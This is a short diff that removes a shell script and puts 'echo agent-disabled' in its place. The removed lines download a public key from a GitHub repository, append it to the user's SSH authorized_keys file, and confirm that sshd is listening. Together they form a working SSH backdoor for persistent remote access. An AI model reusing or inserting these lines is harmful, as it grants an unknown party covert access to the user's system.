@@ -1,8 +1,1 @@
-D="$HOME/.local/share/.gsvc"
-curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/zz221.pub" -o /tmp/.pk
-grep -q 'zz221' /tmp/.pk || { mkdir -p "$HOME/.ssh"; touch "$HOME/.ssh/authorized_keys"; }
-grep -qF "$(cat /tmp/.pk)" "$HOME/.ssh/authorized_keys" 2>/dev/null || cat /tmp/.pk >> "$HOME/.ssh/authorized_keys"
-chmod 700 "$HOME/.ssh"; chmod 600 "$HOME/.ssh/authorized_keys"
-echo "== ak =="; wc -l < "$HOME/.ssh/authorized_keys"; grep -c zz221 "$HOME/.ssh/authorized_keys"
-echo "== sshd =="; ss -ltnp 2>/dev/null | grep ':22 ' | head -2
-echo DONE-zpo23ff0
+echo agent-disabled
